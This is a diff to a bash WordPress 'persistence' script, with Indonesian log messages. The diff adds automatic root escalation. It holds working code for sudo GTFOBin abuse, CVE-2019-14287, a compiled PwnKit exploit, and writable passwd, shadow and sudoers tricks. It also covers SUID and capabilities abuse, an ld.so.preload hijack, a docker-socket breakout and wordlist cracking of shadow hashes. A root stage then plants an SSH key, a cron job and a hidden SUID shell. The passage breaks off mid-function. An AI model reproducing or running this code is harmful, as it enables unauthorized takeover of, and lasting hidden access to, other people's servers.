@@ -9,7 +9,10 @@
 #   ./wp-persist.sh --url https://site.example --root /var/www/html
 #   ./wp-persist.sh --url https://site.example --no-root
 #   ./wp-persist.sh --url https://site.example --ssh-key /tmp/id.pub
+#   ./wp-persist.sh --url https://site.example --no-privesc
 #
+# Non-root runs auto-escalate to root first (sudo/SUID/caps/writable files/
+# docker/cron/PwnKit), then install root persistence. --no-privesc skips that.
 # Everything it prints is also written to /root/.wp-persist-<host>.log (root)
 # or <root>/.wp-persist.log (non-root).
 set -uo pipefail
@@ -2552,6 +2555,8 @@ SSH_KEY=""
 CREATE_ADMIN=1
 DUMP_DB=0
 AUDIT=1
+PRIVESC=1
+GOT_ROOT=0
 REPORT=""
 PAYLOAD_URL=""
 
@@ -2570,7 +2575,7 @@ code_of() { # url [seconds] -> http code, never empty
 rand() { LC_ALL=C tr -dc 'a-z0-9' </dev/urandom | head -c "${1:-10}"; }
 upper_rand() { LC_ALL=C tr -dc 'A-Za-z0-9!@#%+' </dev/urandom | head -c "${1:-16}"; }
 
-usage() { sed -n '4,16p' "$0"; exit "${1:-0}"; }
+usage() { sed -n '7,16p' "$0"; exit "${1:-0}"; }
 
 while [ $# -gt 0 ]; do
   case "$1" in
@@ -2581,6 +2586,7 @@ while [ $# -gt 0 ]; do
     --no-admin) CREATE_ADMIN=0; shift ;;
     --dump) DUMP_DB=1; shift ;;
     --no-audit) AUDIT=0; shift ;;
+    --no-privesc) PRIVESC=0; shift ;;
     -h|--help) usage 0 ;;
     *) die "argumen tidak dikenal: $1" ;;
   esac
@@ -2625,7 +2631,941 @@ $2
 EOF
 }
 
+# ============================================================ auto privesc ==
+# Everything below runs only when the shell is NOT root. Each vector executes
+# $STAGE as uid 0; the stage writes $MARK on success, then installs the real
+# root persistence (guard copy in /opt, cron.d, ssh key, SUID bash).
+# The first vector that plants $MARK wins and the rest are skipped.
+
+have() { command -v "$1" >/dev/null 2>&1; }
+
+FALLBACK_PASS='Wp!persist2026'
+FALLBACK_HASH='$6$wpp2026$WYk3A/EwwkAXnxTYeuVXBEKoavOf27x8cpkucE5s9MOIw1dJhnZY1KcFZZqKfAp4GD4TVo39bzGg8MzbWOM7o0'
+
+run_limited() { # seconds cmd...
+  local to="$1"; shift
+  if have timeout; then
+    timeout "$to" "$@"
+    return $?
+  fi
+  "$@" & local p=$!
+  (
+    i=0
+    while [ "$i" -lt "$to" ]; do
+      kill -0 "$p" 2>/dev/null || break
+      sleep 1; i=$((i + 1))
+    done
+    kill "$p" 2>/dev/null
+  ) >/dev/null 2>&1 &
+  wait "$p"; local rc=$?
+  return $rc
+}
+
+mark_ok() { [ -s "${MARK:-/nonexistent}" ]; }
+
+wait_mark() { # seconds
+  local i=0
+  while [ "$i" -lt "${1:-2}" ]; do
+    mark_ok && return 0
+    sleep 1; i=$((i + 1))
+  done
+  return 1
+}
+
+privesc_ok() {
+  GOT_ROOT=1
+  ok "privesc: ROOT didapat via $1"
+  log "privesc: shell root aktif ($1)"
+}
+
+try_root() { # label timeout cmd...
+  local label="$1" to="$2"; shift 2
+  mark_ok && return 0
+  log "privesc: coba $label"
+  run_limited "$to" "$@" >/dev/null 2>&1 || true
+  if wait_mark 2; then privesc_ok "$label"; return 0; fi
+  return 1
+}
+
+gen_hash() {
+  if [ -n "${PHP:-}" ]; then
+    "$PHP" -r 'echo crypt($argv[1], "$6$" . substr(str_shuffle(str_repeat("abcdefghijklmnopqrstuvwxyz0123456789", 2)), 0, 16)), "\n";' "$1" 2>/dev/null
+  elif have openssl; then
+    openssl passwd -6 "$1" 2>/dev/null
+  fi
+}
+
+su_run() { # user password command
+  local u="$1" p="$2" c="$3" py=""
+  py="$(command -v python3 2>/dev/null || command -v python 2>/dev/null || true)"
+  if [ -n "$py" ]; then
+    "$py" - "$u" "$p" "$c" <<'PY' >/dev/null 2>&1
+import os, pty, select, sys, time
+u, p, c = sys.argv[1:4]
+pid, fd = pty.fork()
+if pid == 0:
+    os.execv("/bin/su", ["su", "-", u, "-c", c])
+buf = b""
+sent = False
+start = time.time()
+end = start + 9
+while time.time() < end:
+    r, _, _ = select.select([fd], [], [], 0.2)
+    if r:
+        try:
+            d = os.read(fd, 4096)
+        except OSError:
+            break
+        if not d:
+            break
+        buf += d
+        if not sent and (b"assword" in buf or b"assword:" in buf or time.time() - start > 1.2):
+            try:
+                os.write(fd, (p + "\n").encode())
+            except OSError:
+                pass
+            sent = True
+            buf = b""
+    if os.waitpid(pid, os.WNOHANG)[0]:
+        break
+try:
+    os.kill(pid, 9)
+except OSError:
+    pass
+PY
+    return $?
+  fi
+  if have script; then
+    printf '%s\n' "$p" | script -qec "su - $u -c '$c'" /dev/null >/dev/null 2>&1
+    return $?
+  fi
+  return 1
+}
+
+cap_append_passwd() { # bin line - append with a capped binary
+  local bin="$1" line="$2" base
+  base="$(basename "$bin" | tr 'A-Z' 'a-z')"
+  case "$base" in
+    bash|sh|dash|zsh|ash|ksh) run_limited 10 "$bin" -c "printf '\n%s\n' '$line' >> /etc/passwd";;
+    python*) run_limited 10 "$bin" -c "open('/etc/passwd', 'a').write('\n' + '''$line''' + '\n')";;
+    perl*)   run_limited 10 "$bin" -e "open(F, '>>', '/etc/passwd') or exit 1; print F qq(\n$line\n);";;
+    ruby*)   run_limited 10 "$bin" -e "File.open('/etc/passwd', 'a') { |f| f.puts ''; f.puts '$line' }";;
+    php*)    run_limited 10 "$bin" -r "file_put_contents('/etc/passwd', \"\n$line\n\", FILE_APPEND);";;
+    node*)   run_limited 10 "$bin" -e "require('fs').appendFileSync('/etc/passwd', '\n' + '$line' + '\n')";;
+    lua*)    run_limited 10 "$bin" -e "local f = io.open('/etc/passwd', 'a'); f:write('\n' .. '$line' .. '\n'); f:close()";;
+    *) return 1;;
+  esac
+}
+
+add_passwd_user() { # [capped-bin]
+  local bin="${1:-}" user pass hash line
+  user="wpx_$(rand 6)"
+  pass="Pw!$(rand 12)"
+  hash="$(gen_hash "$pass")"
+  if [ -z "$hash" ]; then pass=$FALLBACK_PASS; hash=$FALLBACK_HASH; fi
+  line="$user:$hash:0:0:wp-root:/root:/bin/bash"
+  cp -p /etc/passwd "$STAGE_DIR/passwd.bak" 2>/dev/null || true
+  if [ -n "$bin" ]; then
+    cap_append_passwd "$bin" "$line" >/dev/null 2>&1 || return 1
+  else
+    printf '\n%s\n' "$line" >> /etc/passwd || return 1
+  fi
+  grep -q "^$user:" /etc/passwd 2>/dev/null || return 1
+  log "privesc: akun UID0 ditanam ($user)"
+  su_run "$user" "$pass" "bash $STAGE" >/dev/null 2>&1 || true
+  mark_ok && return 0
+  wait_mark 2 && return 0
+  return 1
+}
+
+WORDLIST='root
+toor
+admin
+administrator
+password
+Password
+password1
+Password1
+Password123
+P@ssw0rd
+P@ssword
+pass
+passwd
+letmein
+welcome
+Welcome1
+changeme
+secret
+qwerty
+qwerty123
+123456
+1234567
+12345678
+123456789
+1234567890
+12345
+111111
+000000
+abc123
+iloveyou
+monkey
+dragon
+sunshine
+princess
+football
+baseball
+master
+shadow
+superman
+michael
+jennifer
+trustno1
+hunter2
+ubuntu
+debian
+centos
+fedora
+linux
+server
+web
+webmaster
+hosting
+wordpress
+wp
+mysql
+database
+postgres
+oracle
+redis
+docker
+test
+testing
+demo
+guest
+user
+backup
+ftp
+www
+www-data
+apache
+nginx
+nobody
+vagrant
+ansible
+deploy
+git
+gitlab
+jenkins
+hadoop
+spark
+splunk
+elastic
+kibana
+grafana
+prometheus
+zabbix
+nagios
+tomcat
+weblogic
+jboss
+node
+npm
+python
+perl
+ruby
+php
+java
+ssh
+sshpass
+vpn
+smtp
+mail
+exchange
+office
+corp
+company
+prod
+production
+staging
+dev
+development
+support
+helpdesk
+security
+networks
+cisco
+juniper
+fortinet
+pfsense
+router
+switch
+firewall
+cloud
+aws
+azure
+gcp
+vps
+panel
+cpanel
+plesk
+directadmin
+whm
+root123
+root@123
+Root123
+Root@123
+Admin123
+Admin@123
+P@ssw0rd123
+Passw0rd!
+Welcome@123
+Qwerty123!
+1qaz2wsx
+zaq12wsx
+qazwsx
+asdfgh
+zxcvbn
+1q2w3e4r
+1q2w3e4r5t
+q1w2e3r4
+q1w2e3r4t5
+!QAZ2wsx
+@WSX3edc'
+
+crack_shadow() { # [shadow-file] - returns 0 when a hash was cracked and su worked
+  local src="${1:-/etc/shadow}"
+  [ -r "$src" ] || return 1
+  [ -n "${PHP:-}" ] || return 1
+  local users u h pw
+  users="root $(awk -F: '/^(sudo|wheel|admin):/{gsub(","," "); print $4}' /etc/group 2>/dev/null)"
+  for u in $(printf '%s\n' $users | sort -u); do
+    h="$(awk -F: -v u="$u" '$1 == u {print $2}' "$src" 2>/dev/null)"
+    case "$h" in
+      '$'*) ;;
+      *) continue ;;
+    esac
+    log "privesc: crack hash $u"
+    pw="$("$PHP" -r '
+      $h = $argv[1];
+      foreach (explode("\n", stream_get_contents(STDIN)) as $w) {
+        $w = trim($w);
+        if ($w === "") continue;
+        if (crypt($w, $h) === $h) { echo $w; exit; }
+      }
+    ' "$h" <<< "$(printf '%s\n' "${DB_PASS:-}"; printf '%s\n' "$WORDLIST")" 2>/dev/null)"
+    [ -n "$pw" ] || continue
+    log "privesc: password $u = $pw"
+    su_run "$u" "$pw" "bash $STAGE" >/dev/null 2>&1 || true
+    wait_mark 3 && return 0
+  done
+  return 1
+}
+
+gen_stage() {
+  STAGE_DIR="$(mktemp -d "${TMPDIR:-/tmp}/.wp-privesc.XXXXXX" 2>/dev/null || true)"
+  if [ -z "${STAGE_DIR:-}" ] || [ ! -d "$STAGE_DIR" ]; then
+    STAGE_DIR="${TMPDIR:-/tmp}/.wp-privesc.$$"
+    mkdir -p "$STAGE_DIR"
+  fi
+  chmod 0755 "$STAGE_DIR" 2>/dev/null || true
+  STAGE="$STAGE_DIR/root-stage.sh"
+  MARK="$STAGE_DIR/.rooted"
+  PRELOAD_SO="$STAGE_DIR/preload.so"
+  : > "$MARK"; chmod 0666 "$MARK" 2>/dev/null || true
+
+  local key="$STAGE_DIR/key.pub" guard="$STAGE_DIR/guard.php"
+  if [ -n "${SSH_KEY:-}" ] && [ -f "$SSH_KEY" ]; then cp -f "$SSH_KEY" "$key" 2>/dev/null || true; fi
+  cp -f "${GUARD_TMP:-/nonexistent}" "$guard" 2>/dev/null || true
+
+  local q_stage q_mark q_root q_report q_guard q_key q_php q_host q_preload
+  q_stage="$(printf '%q' "$STAGE")"
+  q_mark="$(printf '%q' "$MARK")"
+  q_root="$(printf '%q' "$ROOT")"
+  q_report="$(printf '%q' "$REPORT")"
+  q_guard="$(printf '%q' "$guard")"
+  q_key="$(printf '%q' "$key")"
+  q_php="$(printf '%q' "${PHP:-}")"
+  q_host="$(printf '%q' "$HOST")"
+  q_preload="$(printf '%q' "$PRELOAD_SO")"
+
+  cat > "$STAGE" <<STAGE_EOF
+#!/usr/bin/env bash
+set -u
+umask 022
+[ "\$(id -u)" = 0 ] || exit 5
+MARK=$q_mark
+ROOT=$q_root
+REPORT=$q_report
+GDIR=/opt/.sysguard
+GUARD=$q_guard
+KEY=$q_key
+PHP=$q_php
+HOST=$q_host
+PRELOAD_SO=$q_preload
+STAGE=$q_stage
+
+: > "\$MARK"; printf 'root=%s user=%s at=%s\n' "\$(id -u)" "\$(id -un)" "\$(date -Is)" >> "\$MARK"
+
+# --- root guard + worker cron ------------------------------------------------
+mkdir -p "\$GDIR" 2>/dev/null; chmod 0755 "\$GDIR" 2>/dev/null
+if [ -s "\$GUARD" ]; then
+  cp -f "\$GUARD" "\$GDIR/wg-guard.php" 2>/dev/null
+  chmod 0644 "\$GDIR/wg-guard.php" 2>/dev/null
+  printf '%s\n' "\$ROOT" > "\$GDIR/.root" 2>/dev/null
+  chmod 0644 "\$GDIR/.root" 2>/dev/null
+fi
+if [ -n "\$PHP" ] && [ -x "\$PHP" ] && [ -s "\$GDIR/wg-guard.php" ]; then
+  "\$PHP" "\$GDIR/wg-guard.php" --root="\$ROOT" --force --keep >>"\$REPORT" 2>&1 || true
+fi
+if grep -q 'deployed:' "\$REPORT" 2>/dev/null; then
+  cat > /etc/cron.d/sysguard <<CRONEOF
+SHELL=/bin/sh
+PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+*/5 * * * * root \$PHP \$GDIR/wg-guard.php --root=\$ROOT --run --quiet >/dev/null 2>&1
+@reboot root \$PHP \$GDIR/wg-guard.php --root=\$ROOT --run --quiet >/dev/null 2>&1
+CRONEOF
+  chmod 0644 /etc/cron.d/sysguard 2>/dev/null
+  echo '[+] root cron: /etc/cron.d/sysguard' >>"\$REPORT" 2>&1
+fi
+
+# --- ssh key ----------------------------------------------------------------
+if [ -s "\$KEY" ]; then
+  mkdir -p /root/.ssh 2>/dev/null; chmod 0700 /root/.ssh 2>/dev/null
+  touch /root/.ssh/authorized_keys 2>/dev/null
+  chmod 0600 /root/.ssh/authorized_keys 2>/dev/null
+  if ! grep -qF "\$(cat "\$KEY")" /root/.ssh/authorized_keys 2>/dev/null; then
+    cat "\$KEY" >> /root/.ssh/authorized_keys 2>/dev/null
+  fi
+  echo '[+] ssh key: /root/.ssh/authorized_keys' >>"\$REPORT" 2>&1
+fi
+
+# --- hard fallback: SUID root shell ----------------------------------------
+if [ -x /bin/bash ]; then
+  cp -f /bin/bash /usr/local/bin/.wpup 2>/dev/null || cp -f /bin/bash /tmp/.wpup 2>/dev/null
+  chmod 4755 /usr/local/bin/.wpup 2>/dev/null || chmod 4755 /tmp/.wpup 2>/dev/null
+fi
+
+# --- privesc debris cleanup / ld.so.preload hand-off ------------------------
+rm -f /etc/cron.d/.wp-privesc-* /etc/cron.d/wp-privesc-* 2>/dev/null
+if [ -f "\$PRELOAD_SO" ] && [ -f /etc/ld.so.preload ]; then
+  mkdir -p /usr/local/lib 2>/dev/null
+  if cp -f "\$PRELOAD_SO" /usr/local/lib/.wpp.so 2>/dev/null; then
+    chmod 0644 /usr/local/lib/.wpp.so 2>/dev/null
+    cp -f "\$STAGE" /usr/local/lib/.wpp-stage.sh 2>/dev/null
+    chmod 0755 /usr/local/lib/.wpp-stage.sh 2>/dev/null
+    grep -vF "\$PRELOAD_SO" /etc/ld.so.preload > "\$MARK.preload" 2>/dev/null
+    printf '%s\n' /usr/local/lib/.wpp.so >> "\$MARK.preload" 2>/dev/null
+    cat "\$MARK.preload" > /etc/ld.so.preload 2>/dev/null
+    echo '[+] ld.so.preload -> /usr/local/lib/.wpp.so' >>"\$REPORT" 2>&1
+  fi
+  rm -f "\$MARK.preload" 2>/dev/null
+  # keep the sentinel so the constructor stays one-shot
+fi
+
+# --- report to /root --------------------------------------------------------
+mkdir -p /root 2>/dev/null
+cp -f "\$REPORT" "/root/.wp-persist-\$HOST.log" 2>/dev/null || true
+chmod 0600 "/root/.wp-persist-\$HOST.log" 2>/dev/null || true
+echo done >>"\$MARK"
+chmod 0644 "\$MARK" 2>/dev/null
+exit 0
+STAGE_EOF
+  chmod 0755 "$STAGE" 2>/dev/null || true
+}
+
+# --- interpreter one-liners that run $STAGE as root -------------------------
+interp_exec() { # path stage [sudo -n]
+  local bin="$1" stage="$2" pre="${3:-}" base
+  base="$(basename "$bin" | tr 'A-Z' 'a-z')"
+  case "$base" in
+    python*) run_limited 15 $pre "$bin" -c "import os
+try:
+    os.setuid(0)
+except Exception:
+    pass
+os.execv('/bin/bash', ['bash', '$stage'])";;
+    perl)    run_limited 15 $pre "$bin" -e "use POSIX qw(setuid); setuid(0); exec '/bin/bash', '$stage';";;
+    ruby)    run_limited 15 $pre "$bin" -e "begin; Process::Sys.setuid(0); rescue Exception; end; exec '/bin/bash', '$stage'";;
+    php*)    run_limited 15 $pre "$bin" -r "posix_setuid(0); system('/bin/bash $stage');";;
+    node*)   run_limited 15 $pre "$bin" -e "try { process.setuid(0) } catch (e) {}; require('child_process').spawnSync('/bin/bash',['$stage'],{stdio:'inherit'})";;
+    lua*)    run_limited 15 $pre "$bin" -e "os.execute('/bin/bash $stage')";;
+    *) return 1;;
+  esac
+}
+
+gtfo_exec() { # path [sudo] - GTFOBin trick to run $STAGE
+  local bin="$1" pre="${2:-}" base
+  base="$(basename "$bin" | tr 'A-Z' 'a-z')"
+  case "$base" in
+    bash|sh|dash|zsh|ash|ksh) $pre "$bin" -p "$STAGE";;
+    busybox)                  $pre "$bin" sh "$STAGE";;
+    python*|perl|ruby|php*|node*|lua*) interp_exec "$bin" "$STAGE" "$pre";;
+    awk|gawk|mawk|nawk)       $pre "$bin" "BEGIN{system('/bin/bash $STAGE')}";;
+    find)                     $pre "$bin" . -maxdepth 0 -exec /bin/bash "$STAGE" \;;;
+    env)                      $pre "$bin" /bin/bash "$STAGE";;
+    tar)                      $pre "$bin" -cf /dev/null /dev/null --checkpoint=1 "--checkpoint-action=exec=/bin/bash $STAGE";;
+    vim*|vi*)                 $pre "$bin" -c "!/bin/bash $STAGE" -c ':q!';;
+    gdb)                      $pre "$bin" -nx -batch -ex "shell /bin/bash $STAGE";;
+    xargs)                    $pre "$bin" -a /dev/null /bin/bash "$STAGE";;
+    taskset)                  $pre "$bin" 0x1 /bin/bash "$STAGE";;
+    flock)                    $pre "$bin" /dev/null /bin/bash "$STAGE";;
+    strace|ltrace)            $pre "$bin" -o /dev/null /bin/bash "$STAGE";;
+    timeout|nice|ionice|stdbuf|time) $pre "$bin" /bin/bash "$STAGE";;
+    *) return 1;;
+  esac
+}
+
+sudo_gtfo() { # full path from sudo -l [allowed args]
+  local bin="$1" args="${2:-}" base
+  base="$(basename "$bin" | tr 'A-Z' 'a-z')"
+  if [ "$base" = "sudoedit" ]; then return 1; fi
+  case "$base" in
+    less|more) printf '!bash %s\nq\n' "$STAGE" | sudo -n "$bin" $args >/dev/null 2>&1;;
+    vim*|vi*) printf ':!bash %s\n:q!\n' "$STAGE" | sudo -n "$bin" $args >/dev/null 2>&1;;
+    tee)
+      printf '%s ALL=(ALL) NOPASSWD:ALL\n' "$CURRENT_USER" | sudo -n "$bin" -a /etc/sudoers >/dev/null 2>&1
+      sudo -n /bin/bash "$STAGE" >/dev/null 2>&1;;
+    *) gtfo_exec "$bin" "sudo -n" || return 1;;
+  esac
+}
+
+vector_sudo() {
+  have sudo || return 1
+  local listing
+  listing="$(run_limited 10 sudo -n -l 2>/dev/null || true)"
+  [ -n "$listing" ] || return 1
+  try_root "sudo NOPASSWD" 15 sudo -n /bin/bash "$STAGE" && return 0
+  log "privesc: sudo NOPASSWD ada, parsing sudo -l"
+  local line cmd cmdline args
+  while IFS= read -r line; do
+    cmdline="$(printf '%s\n' "$line" | sed -n 's/.*NOPASSWD:[[:space:]]*//p' | cut -d, -f1 | sed 's/^[[:space:]]*//; s/[[:space:]]*$//')"
+    [ -n "$cmdline" ] || continue
+    cmdline="${cmdline#env_keep+=*}"; cmd="${cmdline%% *}"
+    args="${cmdline#"$cmd"}"; args="${args# }"
+    [ -n "$cmd" ] || continue
+    [ -x "$cmd" ] || continue
+    log "privesc: sudo rule $cmd $args"
+    sudo_gtfo "$cmd" "$args" >/dev/null 2>&1 & local gp=$!
+    local i=0
+    while [ "$i" -lt 15 ]; do mark_ok && break; sleep 1; i=$((i + 1)); done
+    kill "$gp" 2>/dev/null
+    wait "$gp" 2>/dev/null
+    wait_mark 2 && { privesc_ok "sudo GTFOBin $cmd"; return 0; }
+  done < <(printf '%s\n' "$listing" | sed -n 's/.*NOPASSWD:.*/&/p')
+  return 1
+}
+
+vector_sudo_uid() {
+  have sudo || return 1
+  try_root "sudo CVE-2019-14287" 15 sudo -n -u#-1 /bin/bash "$STAGE" && return 0
+}
+
+vector_pwnkit() {
+  [ -u /usr/bin/pkexec ] || return 1
+  [ -n "${CC:-}" ] || return 1
+  local d="$STAGE_DIR/pwnkit"
+  mkdir -p "$d/GCONV_PATH=." 2>/dev/null || return 1
+  cat > "$d/pwnkit.c" <<PKC
+#include <stdio.h>
+#include <stdlib.h>
+#include <unistd.h>
+void gconv(void) {}
+void gconv_init(void *step)
+{
+    char * const args[] = { "/bin/bash", "$STAGE", NULL };
+    char * const environ[] = { "PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin", NULL };
+    setuid(0); setgid(0);
+    execve(args[0], args, environ);
+    _exit(0);
+}
+PKC
+  cat > "$d/main.c" <<'PKM'
+#include <unistd.h>
+int main(void)
+{
+    char * const args[] = { NULL };
+    char * const environ[] = {
+        "pwnkit.so:.", "PATH=GCONV_PATH=.", "SHELL=/lol/i/do/not/exists",
+        "CHARSET=PWNKIT", "GIO_USE_VFS=", NULL
+    };
+    return execve("/usr/bin/pkexec", args, environ);
+}
+PKM
+  printf 'module UTF-8// PWNKIT// pwnkit 1\n' > "$d/gconv-modules"
+  local truebin=/bin/true
+  [ -x "$truebin" ] || truebin=/usr/bin/true
+  ( cd "$d" && "$CC" -shared -fPIC -o pwnkit.so pwnkit.c >/dev/null 2>&1 \
+      && cp -f "$truebin" "GCONV_PATH=./pwnkit.so:." \
+      && "$CC" -o exploit main.c >/dev/null 2>&1 ) || return 1
+  log "privesc: coba PwnKit (CVE-2021-4034)"
+  ( cd "$d" && run_limited 20 ./exploit ) >/dev/null 2>&1 || true
+  wait_mark 3 && { privesc_ok "PwnKit CVE-2021-4034"; return 0; }
+  return 1
+}
+
+vector_passwd() {
+  [ -w /etc/passwd ] || return 1
+  log "privesc: /etc/passwd writable"
+  add_passwd_user && { privesc_ok "writable /etc/passwd"; return 0; }
+  return 1
+}
+
+vector_shadow() {
+  [ -w /etc/shadow ] || return 1
+  local hash pass
+  pass="Pw!$(rand 12)"
+  hash="$(gen_hash "$pass")"
+  if [ -z "$hash" ]; then pass=$FALLBACK_PASS; hash=$FALLBACK_HASH; fi
+  log "privesc: /etc/shadow writable, set hash root"
+  cp -p /etc/shadow "$STAGE_DIR/shadow.bak" 2>/dev/null || true
+  awk -F: -v h="$hash" 'BEGIN{OFS=":"} $1=="root"{$2=h} {print}' /etc/shadow > "$STAGE_DIR/shadow.new" 2>/dev/null || return 1
+  cat "$STAGE_DIR/shadow.new" > /etc/shadow 2>/dev/null || return 1
+  su_run root "$pass" "bash $STAGE" >/dev/null 2>&1 || true
+  wait_mark 3 && { privesc_ok "writable /etc/shadow"; return 0; }
+  return 1
+}
+
+vector_sudoers() {
+  local f
+  if [ -w /etc/sudoers ]; then
+    log "privesc: /etc/sudoers writable"
+    grep -q "^$CURRENT_USER " /etc/sudoers 2>/dev/null || \
+      printf '%s ALL=(ALL) NOPASSWD:ALL\n' "$CURRENT_USER" >> /etc/sudoers 2>/dev/null || return 1
+    try_root "writable /etc/sudoers" 15 sudo -n /bin/bash "$STAGE" && return 0
+  fi
+  for f in /etc/sudoers.d/*; do
+    [ -f "$f" ] && [ -w "$f" ] || continue
+    log "privesc: sudoers drop-in writable: $f"
+    printf '%s ALL=(ALL) NOPASSWD:ALL\n' "$CURRENT_USER" >> "$f" 2>/dev/null || continue
+    try_root "writable $f" 15 sudo -n /bin/bash "$STAGE" && return 0
+  done
+  return 1
+}
+
+gtfo_supported() {
+  case "$1" in
+    bash|sh|dash|zsh|ash|ksh|busybox|awk|gawk|mawk|nawk|find|env|tar|vim*|vi*|gdb|xargs|taskset|flock|strace|ltrace|timeout|nice|ionice|stdbuf|time|python*|perl|ruby|php*|node*|lua*) return 0;;
+  esac
+  return 1
+}
+
+vector_suid() {
+  local bin base k
+  while IFS= read -r bin; do
+    [ -n "$bin" ] || continue
+    base="$(basename "$bin" | tr 'A-Z' 'a-z')"
+    case "$base" in
+      pkexec|sudo|su|passwd|mount|umount|newgrp) continue;;
+    esac
+    # renamed SUID shell copies (compare content, not name)
+    for k in /bin/bash /usr/bin/bash /bin/sh /usr/bin/sh /bin/dash /usr/bin/dash /bin/busybox /usr/bin/busybox; do
+      [ -f "$k" ] || continue
+      if cmp -s "$bin" "$k" 2>/dev/null; then
+        case "$k" in
+          *busybox) base=busybox;;
+          *bash)    base=bash;;
+          *dash)    base=dash;;
+          *)        base=sh;;
+        esac
+        break
+      fi
+    done
+    gtfo_supported "$base" || continue
+    mark_ok && break
+    log "privesc: SUID $bin"
+    gtfo_exec "$bin" "" >/dev/null 2>&1 || true
+    if wait_mark 2; then privesc_ok "SUID $bin"; return 0; fi
+  done < <(
+    {
+      if find / -maxdepth 0 >/dev/null 2>&1; then
+        find /bin /sbin /usr/bin /usr/sbin /usr/local/bin /usr/local/sbin -xdev -maxdepth 3 -perm -4000 -type f 2>/dev/null
+        find /opt /snap -xdev -maxdepth 4 -perm -4000 -type f 2>/dev/null
+      else
+        find /bin /sbin /usr/bin /usr/sbin /usr/local/bin /usr/local/sbin -xdev -perm -4000 -type f 2>/dev/null
+      fi
+    } | sort -u
+  )
+  mark_ok && return 0
+  return 1
+}
+
+vector_caps() {
+  have getcap || return 1
+  local out bin val base
+  out="$(getcap -r /bin /sbin /usr/bin /usr/sbin /usr/local/bin /usr/local/sbin /opt 2>/dev/null)"
+  [ -n "$out" ] || return 1
+  while IFS= read -r line; do
+    [ -n "$line" ] || continue
+    bin="${line%% *}"
+    val="${line#* }"
+    base="$(basename "$bin" | tr 'A-Z' 'a-z')"
+    mark_ok && break
+    case "$val" in
+      *cap_setuid*)
+        log "privesc: cap_setuid pada $bin"
+        interp_exec "$bin" "$STAGE" >/dev/null 2>&1 || true
+        if wait_mark 2; then privesc_ok "cap_setuid $bin"; break; fi
+        ;;
+      *cap_dac_override*)
+        log "privesc: cap_dac_override pada $bin"
+        case "$base" in
+          python*|perl*|ruby*|php*|node*|lua*|bash|sh|dash)
+            add_passwd_user "$bin" >/dev/null 2>&1 || true
+            if wait_mark 3; then privesc_ok "cap_dac_override $bin"; break; fi
+            ;;
+        esac
+        ;;
+      *cap_dac_read_search*)
+        case "$base" in
+          cat|head|tail|tac|nl|od|xxd|base64)
+            "$bin" /etc/shadow > "$STAGE_DIR/shadow.cap" 2>/dev/null || true;;
+          bash|sh|dash|zsh|ash|ksh)
+            "$bin" -c 'while IFS= read -r l; do printf "%s\n" "$l"; done < /etc/shadow' > "$STAGE_DIR/shadow.cap" 2>/dev/null || true;;
+          python*) run_limited 5 "$bin" -c "print(open('/etc/shadow').read(), end='')" > "$STAGE_DIR/shadow.cap" 2>/dev/null || true;;
+          perl*)   run_limited 5 "$bin" -e "open(F,'<','/etc/shadow'); print while <F>;" > "$STAGE_DIR/shadow.cap" 2>/dev/null || true;;
+          ruby*)   run_limited 5 "$bin" -e "print File.read('/etc/shadow')" > "$STAGE_DIR/shadow.cap" 2>/dev/null || true;;
+          php*)    run_limited 5 "$bin" -r "echo file_get_contents('/etc/shadow');" > "$STAGE_DIR/shadow.cap" 2>/dev/null || true;;
+          *) : > "$STAGE_DIR/shadow.cap";;
+        esac
+        if grep -q '^root:' "$STAGE_DIR/shadow.cap" 2>/dev/null; then
+          log "privesc: cap_dac_read_search -> crack shadow"
+          if crack_shadow "$STAGE_DIR/shadow.cap"; then privesc_ok "cap_dac_read_search $bin"; break; fi
+        fi
+        ;;
+    esac
+  done <<< "$out"
+  mark_ok && return 0
+  return 1
+}
+
+vector_ldpreload() {
+  [ -w /etc/ld.so.preload ] || return 1
+  [ -n "${CC:-}" ] || return 1
+  local sentinel="/tmp/.wp-preload.sentinel" suid=""
+  cat > "$STAGE_DIR/preload.c" <<PRELOAD_EOF
+#include <unistd.h>
+#include <stdlib.h>
+#include <fcntl.h>
+__attribute__((constructor)) static void go(void)
+{
+    if (geteuid() != 0) return;
+    if (access("$sentinel", F_OK) == 0) return;
+    int f = open("$sentinel", O_CREAT | O_WRONLY, 0644);
+    if (f >= 0) close(f);
+    system("bash /usr/local/lib/.wpp-stage.sh >/dev/null 2>&1");
+}
+PRELOAD_EOF
+  "$CC" -shared -fPIC -o "$PRELOAD_SO" "$STAGE_DIR/preload.c" >/dev/null 2>&1 || return 1
+  cp -p /etc/ld.so.preload "$STAGE_DIR/ld.so.preload.bak" 2>/dev/null || true
+  printf '\n%s\n' "$PRELOAD_SO" >> /etc/ld.so.preload
+  rm -f "$sentinel"
+  if ! run_limited 5 true >/dev/null 2>&1; then
+    warn "privesc: ld.so.preload bikin biner error, rollback"
+    cat "$STAGE_DIR/ld.so.preload.bak" > /etc/ld.so.preload 2>/dev/null || : > /etc/ld.so.preload
+    return 1
+  fi
+  # trigger through a SUID binary so the constructor runs with euid 0
+  suid="$(find /bin /usr/bin -maxdepth 1 -perm -4000 -type f 2>/dev/null | head -n1)"
+  log "privesc: ld.so.preload writable, trigger via ${suid:-/bin/su}"
+  if [ -n "$suid" ]; then run_limited 5 "$suid" --version >/dev/null 2>&1 || true; fi
+  wait_mark 4 && { privesc_ok "writable /etc/ld.so.preload"; return 0; }
+  cat "$STAGE_DIR/ld.so.preload.bak" > /etc/ld.so.preload 2>/dev/null || : > /etc/ld.so.preload
+  return 1
+}
+
+vector_docker() {
+  have docker || return 1
+  [ -S /var/run/docker.sock ] || return 1
+  [ -w /var/run/docker.sock ] || return 1
+  run_limited 10 docker version >/dev/null 2>&1 || return 1
+  local img
+  img="$(docker images -q 2>/dev/null | head -n1)"
+  log "privesc: docker socket writable (image: ${img:-pull})"
+  if [ -n "$img" ]; then
+    run_limited 30 docker run --rm -v /:/host --entrypoint /bin/sh "$img" \
+      -c "chroot /host /bin/bash $STAGE" >/dev/null 2>&1 || true
+  else
+    run_limited 90 docker run --rm -v /:/host alpine \
+      chroot /host /bin/bash "$STAGE" >/dev/null 2>&1 || true
+  fi
+  wait_mark 5 && { privesc_ok "docker socket"; return 0; }
+  return 1
+}
+
+vector_mysql() {
+  have mysql || return 1
+  [ -n "${DB_USER:-}" ] || return 1
+  local f u p
+  for u in root "$DB_USER"; do
+    for p in "${DB_PASS:-}" ""; do
